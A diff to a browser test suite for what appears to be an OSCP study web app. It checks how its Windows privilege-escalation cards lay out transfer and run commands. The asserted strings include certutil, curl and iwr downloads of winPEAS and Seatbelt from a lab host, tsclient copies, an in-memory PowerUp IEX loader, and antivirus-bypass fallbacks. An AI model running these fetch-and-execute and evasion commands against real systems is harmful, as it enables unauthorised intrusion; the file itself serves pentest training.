@@ -412,18 +412,22 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
             steps:[...c.querySelectorAll('.cmd-list > .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('code.cmd-code').textContent),
             fold:[...c.querySelectorAll('.fallback-wrap .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>[b.querySelector('code.cmd-code').textContent,(b.querySelector('.fallback-when')||{}).textContent||''])}""", cid)
     w = rv('v3-sa-37')
-    chk('WinPEAS card on an RDP box: Remmina, then the tsclient copy, then the file check, then the run',
-        w['on'] == ['RDP'] and w['steps'][1] == '' and w['steps'][2] == 'copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe'
-        and w['steps'][3] == 'cmd /c "if exist C:\\Windows\\Temp\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][4].startswith('start /b'), str(w['steps'][:5]))
+    # 2026-12-12: everything stages in %TEMP%, every on-box line is cmd /c wrapped
+    chk('WinPEAS card on an RDP box: echo %TEMP%, Remmina, the tsclient copy, the file check, then the run',
+        w['on'] == ['RDP'] and w['steps'][1] == 'cmd /c "echo %TEMP%"' and w['steps'][2] == '' and w['steps'][3] == 'cmd /c "copy \\\\tsclient\\evil\\winPEASx64.exe %TEMP%\\wp.exe"'
+        and w['steps'][4] == 'cmd /c "if exist %TEMP%\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][5] == 'cmd /c "%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1"', str(w['steps'][:6]))
+    chk('no C:\\Windows\\Temp left on the WinPEAS card, and every on-box line is cmd /c, upload/download or Invoke-Binary',
+        js("""const L=data.find(i=>i.id==='v3-sa-37').alternatives.filter(a=>!a.step&&a.env!=='kali');
+            return !L.some(a=>/Windows\\\\Temp/.test(a.cmd))&&L.every(a=>/^(cmd \\/c "|upload |download |Invoke-Binary |powershell -ep bypass -c "IEX)/.test(a.cmd))"""))
     chk('no FIRST LOOK: the card opens on a pointer step to Situational awareness, then TRANSFER',
         js("""const c=document.querySelector('.task-card[data-id="v3-sa-37"]');const b=c.querySelector('.cmd-list > .cmd-block.cmd-step');
             return !!b&&/Situational awareness first \\(Task 1\\)/.test(b.textContent)&&!!b.querySelector('.step-links button')
               &&!/FIRST LOOK/.test(c.textContent)&&!data.find(i=>i.id==='v3-sa-37').commands.concat(data.find(i=>i.id==='v3-sa-37').alternatives).some(a=>a.cmd==='whoami /all')"""))
     chk('xfreerdp3 folds under Remmina, certutil and iwr fold under the copy with the share-name note',
         any(c.startswith('xfreerdp3') and 'Remmina is not set up' in t for c, t in w['fold'])
-        and any(c.startswith('certutil') and "dir \\\\tsclient shows the share name if it isn't evil" in t for c, t in w['fold'])
-        and any(c.startswith('powershell -c "iwr') for c, _ in w['fold']), str(w['fold'][:4]))
-    chk('no HTTP-route certutil leaks into the RDP view as a primary', not any(c.startswith('certutil') for c in w['steps']))
+        and any(c.startswith('cmd /c "certutil') and "dir \\\\tsclient shows the share name if it isn't evil" in t for c, t in w['fold'])
+        and not any('iwr' in c or 'upload ' in c or 'curl' in c for c, _ in w['fold'] if 'winPEAS' in c), str(w['fold'][:4]))
+    chk('no HTTP-route certutil leaks into the RDP view as a primary', not any('certutil' in c for c in w['steps']))
     chk('the Remmina line is a plain step: text, no code box, badged RUN ON KALI in the card accent',
         js("""const b=[...document.querySelectorAll('.task-card[data-id="v3-sa-37"] .cmd-block.cmd-step')].find(b=>!b.classList.contains('access-hide')&&/Remmina/.test(b.textContent));
             return !!b&&getComputedStyle(b.querySelector('.cmd-row')).display==='none'&&/Connect with your Remmina profile/.test(b.textContent)
@@ -431,31 +435,50 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
               &&(()=>{const hex=v=>v.trim().replace(/^#(..)(..)(..)$/,(m,r,g,bb)=>'rgb('+parseInt(r,16)+', '+parseInt(g,16)+', '+parseInt(bb,16)+')');const cs=getComputedStyle(b.closest('.task-card'));const bg=getComputedStyle(b.querySelector('.kali-badge')).backgroundColor;return bg===hex(cs.getPropertyValue('--cat-deep'))||bg===hex(cs.getPropertyValue('--cat'))})()"""))
     alts = js("""const c=document.querySelector('.task-card[data-id="v3-sa-37"]');
         return [...c.querySelectorAll('.cmd-list > .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('code.cmd-code').textContent)""")
-    chk('PowerUp and PrivescCheck are folded fallbacks, not numbered steps',
-        not any('PowerUp' in c or 'PrivescCheck' in c for c in alts), str(alts))
-    chk('RDP: Seatbelt is its own chain - tsclient copy, if-exist check, -group=user; -group=all folded',
-        alts[-3:] == ['copy \\\\tsclient\\evil\\Seatbelt.exe C:\\Windows\\Temp\\sb.exe',
-                      'cmd /c "if exist C:\\Windows\\Temp\\sb.exe (echo OK) else (echo MISSING)"',
-                      'C:\\Windows\\Temp\\sb.exe -group=user'], str(alts[-3:]))
+    # 2026-12-12 (v9): v3-sa-37 restructured - PowerUp is the in-memory fallback
+    # under the wp.exe CHECK, not its own transfer/check/run block. Seatbelt is
+    # a collapsed OPTIONAL section at the bottom (one step pointer + chain folded).
+    j37 = js("return data.find(i=>i.id==='v3-sa-37')")
+    pu_fallbacks = [a for a in j37['alternatives'] if a.get('section') == 'CHECK' and 'PowerUp' in a.get('cmd', '')]
+    chk('PowerUp is a fallback under CHECK (in-memory IEX), not its own transfer block',
+        any(a.get('fallback') and 'IEX(New-Object' in a['cmd'] and 'Invoke-AllChecks' in a['cmd'] and 'MISSING' in (a.get('useWhen') or '') for a in pu_fallbacks)
+        and not any(a['cmd'].startswith('cmd /c "copy \\\\tsclient\\evil\\PowerUp.ps1') for a in j37['alternatives']),
+        str([a['cmd'][:60] for a in pu_fallbacks]))
+    opt_sec = [a for a in j37['alternatives'] if 'OPTIONAL' in (a.get('section') or '').upper()]
+    chk('Seatbelt section renamed and collapsed-by-default: one step explainer + every chain item fallback:true',
+        opt_sec and opt_sec[0].get('step') is True and 'EXTRA CONTEXT' in opt_sec[0]['section']
+        and all(a.get('fallback') or a.get('step') for a in opt_sec)
+        and any('Seatbelt.exe' in a.get('cmd', '') for a in opt_sec),
+        str([(a.get('step', False), a.get('fallback', False), a['cmd'][:40]) for a in opt_sec[:4]]))
     on = js("return [...document.querySelectorAll('.task-card[data-id=\"v3-sa-37\"] .access-bar:not(.shell-bar) .access-chip')].map(c=>c.textContent)")
     chk('WinPEAS picker: cmd (rev shell) · PowerShell (evil-winrm) · RDP', on[1:] == ['cmd (rev shell)', 'PowerShell (evil-winrm)', 'RDP'], str(on))
     js("setAccessChoice('v3-sa-37','PowerShell (evil-winrm)');renderAll()"); page.wait_for_timeout(500)
     pw = rv('v3-sa-37')
-    chk('PowerShell route: no & chaining, no start /b, no curl -o; iwr -OutFile folded, foreground run, download back',
+    chk('PowerShell route: no & outside quotes, no start /b; curl/iwr/upload folded, Invoke-Binary folded, foreground run, download back',
         not any(__import__('re').sub(r"'[^']*'|\"[^\"]*\"|\\d?>&\\d", '', c).count('&') for c in pw['steps'])
-        and not any(c.startswith('start /b') or c.startswith('curl ') for c in pw['steps'] + [f for f, _ in pw['fold']])
-        and any(c.startswith('iwr http://10.0.0.1:8081/winPEASx64.exe -OutFile') for c, _ in pw['fold'])
-        and 'cmd /c "C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1"' in pw['steps'] and 'download C:/Windows/Temp/wp.txt wp.txt' in pw['steps'], str(pw['steps']))
+        and not any('start /b' in c for c in pw['steps'] + [f for f, _ in pw['fold']])
+        and any(c.startswith('cmd /c "curl http://10.0.0.1:8081/winPEASx64.exe -o %TEMP%') for c, _ in pw['fold'])
+        and any(c.startswith('cmd /c "powershell -c iwr http://10.0.0.1:8081/winPEASx64.exe -OutFile %TEMP%') for c, _ in pw['fold'])
+        and any(c == 'upload /home/mark/evil/winPEASx64.exe C:/Users/<USER>/AppData/Local/Temp/wp.exe' for c, _ in pw['fold'])
+        and any(c == 'Invoke-Binary /home/mark/evil/winPEASx64.exe' and 'AV ate the file' in t for c, t in pw['fold'])
+        and 'cmd /c "%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1"' in pw['steps'] and 'download C:/Users/<USER>/AppData/Local/Temp/wp.txt wp.txt' in pw['steps'], str(pw['steps']))
     js("setAccessChoice('v3-sa-37','cmd (rev shell)');renderAll()"); page.wait_for_timeout(500)
     sb = rv('v3-sa-37')
-    chk('cmd route: start /b run, no evil-winrm download', any(c.startswith('start /b') for c in sb['steps']) and not any(c.startswith('download ') for c in sb['steps']), str(sb['steps']))
-    chk('shell route: Seatbelt by certutil, curl -o and iwr folded, check, -group=user; winPEAS has the same chain',
-        'certutil -urlcache -f http://10.0.0.1:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe' in sb['steps']
-        and any(c.startswith('curl http://10.0.0.1:8081/Seatbelt.exe -o ') for c, _ in sb['fold'])
-        and any(c.startswith('powershell -c "iwr') and 'Seatbelt' in c for c, _ in sb['fold'])
-        and any(c.startswith('curl http://10.0.0.1:8081/winPEASx64.exe -o ') for c, _ in sb['fold'])
-        and sb['steps'].index('C:\\Windows\\Temp\\sb.exe -group=user') == sb['steps'].index('cmd /c "if exist C:\\Windows\\Temp\\sb.exe (echo OK) else (echo MISSING)"') + 1
-        and any(c == 'C:\\Windows\\Temp\\sb.exe -group=all' and 'thorough but noisy' in t for c, t in sb['fold']), str(sb['steps']))
+    chk('cmd route: same foreground run, start /b and taskkill folded, no evil-winrm upload/download/Invoke-Binary anywhere',
+        'cmd /c "%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1"' in sb['steps']
+        and any(c == 'cmd /c "start /b %TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1"' for c, _ in sb['fold'])
+        and any(c == 'cmd /c "taskkill /F /IM wp.exe"' and 'hung >10 min' in t for c, t in sb['fold'])
+        and not any(c.startswith(('download ', 'upload ', 'Invoke-Binary')) for c in sb['steps'] + [f for f, _ in sb['fold']]), str(sb['steps']))
+    # 2026-12-12: shell route - winPEAS chain unchanged; Seatbelt is now the collapsed
+    # OPTIONAL - EXTRA CONTEXT section (one step explainer, all commands folded).
+    chk('shell route: winPEAS chain intact, curl/iwr folded; Seatbelt lines live only in the OPTIONAL fold, with a step explainer on the main path',
+        any(c.startswith('cmd /c "certutil -urlcache -f http://10.0.0.1:8081/winPEASx64.exe ') for c in sb['steps'])
+        and any(c.startswith('cmd /c "curl http://10.0.0.1:8081/winPEASx64.exe -o ') for c, _ in sb['fold'])
+        and any(c.startswith('cmd /c "certutil -urlcache -f http://10.0.0.1:8081/winPEAS.bat') and 'AV' in t for c, t in sb['fold'])
+        and not any('Seatbelt.exe' in c or 'sb.exe' in c for c in sb['steps'])
+        and any('Seatbelt' in c and 'extra context' in t for c, t in sb['fold'])
+        and any(c == 'cmd /c "%TEMP%\\sb.exe -group=user > %TEMP%\\sb.txt 2>&1"' for c, _ in sb['fold']),
+        str(sb['steps']))
     chk('no dir-based file check left on any card',
         not js("return data.some(i=>(i.commands||[]).concat(i.alternatives||[]).some(a=>a.cmd.startsWith('cmd /c \\\"dir C:')))"))
     rd = js("""const r=data.find(i=>i.id==='v4-wpe-read');return [r.title,r.alternatives.filter(a=>a.step).map(a=>a.links.map(l=>l[0]))]""")
@@ -477,7 +500,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
       return data.filter(i=>['v3-sa-37','v3-sa-39','v3-sa-42c','v3-sa-42d','v3-ad-1','v3-shell-2','v3-sa-postwin','v3-sa-postwin-standalone','v3-pivot-0'].includes(i.id))
         .filter(i=>{const L=(i.commands||[]).concat(i.alternatives||[]);
           const rdp=L.filter(c=>/RDP/.test(c.route||''));
-          return !(rdp.some(c=>c.step&&/Remmina profile/.test(c.explanation))&&rdp.some(c=>c.cmd.startsWith('xfreerdp3'))&&rdp.some(c=>c.cmd.startsWith('copy \\\\\\\\tsclient'))&&rdp.some(c=>c.cmd.startsWith('certutil'))&&L.some(c=>c.cmd.startsWith('cmd /c "dir C:')||c.cmd.startsWith('cmd /c "if exist C:')||c.cmd.startsWith('cmd /c "for %f in')))}).map(i=>i.id)""")
+          return !(rdp.some(c=>c.step&&/Remmina profile/.test(c.explanation))&&rdp.some(c=>c.cmd.startsWith('xfreerdp3'))&&rdp.some(c=>/^(cmd \\/c ")?copy \\\\\\\\tsclient/.test(c.cmd))&&rdp.some(c=>/^(cmd \\/c ")?certutil/.test(c.cmd))&&L.some(c=>c.cmd.startsWith('cmd /c "dir C:')||c.cmd.startsWith('cmd /c "if exist ')||c.cmd.startsWith('cmd /c "for %f in')))}).map(i=>i.id)""")
     chk('every tool-transfer card has the full RDP route and a file check', bad == [], str(bad))
     js("localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');setLastRoute('');save();fields()")
 
@@ -585,7 +608,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         not js("return data.some(i=>(i.commands||[]).concat(i.alternatives||[]).some(a=>/^(download|upload) /.test(a.cmd)&&a.cmd.includes('\\\\')))"))
     chk('the WinPEAS download line uses forward slashes and notes the launch folder',
         js("""const a=data.find(i=>i.id==='v3-sa-37').alternatives.find(x=>/^download /.test(x.cmd));
-            return a.cmd==='download C:/Windows/Temp/wp.txt wp.txt'&&/folder you launched evil-winrm from/.test(a.explanation)"""))
+            return a.cmd==='download C:/Users/<USER>/AppData/Local/Temp/wp.txt wp.txt'&&/folder you launched evil-winrm from/.test(a.explanation)"""))
 
     chk('no JS errors', not errors, str(errors))
 
